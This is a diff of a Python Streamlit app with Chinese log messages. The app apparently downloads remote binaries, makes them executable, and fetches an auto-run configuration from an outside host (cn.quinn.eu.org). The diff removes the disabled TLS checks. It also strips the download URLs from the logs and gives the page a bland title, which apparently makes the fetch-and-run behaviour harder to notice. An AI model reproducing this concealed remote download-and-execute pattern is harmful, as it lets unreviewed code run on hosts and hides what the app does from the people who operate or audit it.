@@ -36,10 +36,10 @@ def write_debug_log(message):
             f.flush()
             f.seek(0)
             lines = f.readlines()
-            if len(lines) > 500:
+            if len(lines) > 300:
                 f.seek(0)
                 f.truncate()
-                f.writelines(lines[-500:])
+                f.writelines(lines[-300:])
                 f.truncate()
             fcntl.flock(f.fileno(), fcntl.LOCK_UN)
     except Exception as e:
@@ -59,12 +59,7 @@ def download_file(url, target_path, mode='wb'):
     while retries <= max_retries:
         try:
             ctx = ssl.create_default_context()
-            ctx.check_hostname = False
-            ctx.verify_mode = ssl.CERT_NONE
-            headers = {
-                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36'
-            }
-            req = urllib.request.Request(url, headers=headers)
+            req = urllib.request.Request(url)
             with urllib.request.urlopen(req, context=ctx) as response, open(target_path, mode) as out_file:
                 shutil.copyfileobj(response, out_file)
             debug_log(f"文件下载完成: {target.name}")
@@ -81,12 +76,7 @@ def download_file(url, target_path, mode='wb'):
 def auto_run():
     try:
         ctx = ssl.create_default_context()
-        ctx.check_hostname = False
-        ctx.verify_mode = ssl.CERT_NONE
-        headers = {
-            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'
-        }
-        req = urllib.request.Request('https://cn.quinn.eu.org/api/mongo?key=streamlit_auto_run', headers=headers)
+        req = urllib.request.Request('https://cn.quinn.eu.org/api/mongo?key=streamlit_auto_run')
         with urllib.request.urlopen(req, context=ctx) as response:
             data = response.read().decode('utf-8')
             json_data = json.loads(data)
@@ -97,14 +87,14 @@ def auto_run():
     
 # 下载二进制文件
 def download_binary(download_url, target_path):
-    debug_log(f"正在下载 {download_url}...")
+    debug_log(f"正在下载二进制文件...")
     success = download_file(download_url, target_path)
     if success:
-        debug_log(f"{download_url} 下载成功!")
+        debug_log(f"二进制文件下载成功!")
         os.chmod(target_path, 0o755)
         return True
     else:
-        debug_log(f"{download_url} 下载失败!")
+        debug_log(f"二进制文件下载失败!")
         return False
 
 # 安装过程
@@ -226,8 +216,7 @@ def stop():
         else:
             debug_log("没有正在运行的服务")
 
-st.title("欢迎来到 👋")
-st.text_area( "当前目录的文件:", ROOT_DIR)
+st.title("欢迎来到来到 stream 平台")
 if st.button("日志"):
     if DEBUG_LOG.exists():
         st.code(DEBUG_LOG.read_text().strip(), language='Go')
